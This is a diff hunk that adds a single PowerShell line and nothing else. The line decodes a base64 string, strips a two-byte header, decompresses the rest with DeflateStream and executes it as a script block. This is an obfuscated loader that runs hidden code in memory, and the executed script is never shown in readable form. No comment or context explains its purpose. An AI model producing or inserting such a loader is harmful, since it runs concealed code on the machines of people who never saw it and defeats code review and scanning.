@@ -1,0 +1,1 @@
+$s=New-Object System.IO.MemoryStream(,[System.Convert]::FromBase64String('eNoLL8osSdX1Ly0pKC1RUCpKrdAtLklMT1UCAHA9CL4='));$s.ReadByte();$s.ReadByte();&([scriptblock]::create((New-Object System.IO.StreamReader(New-Object System.IO.Compression.DeflateStream($s,[System.IO.Compression.CompressionMode]::Decompress))).ReadToEnd()))
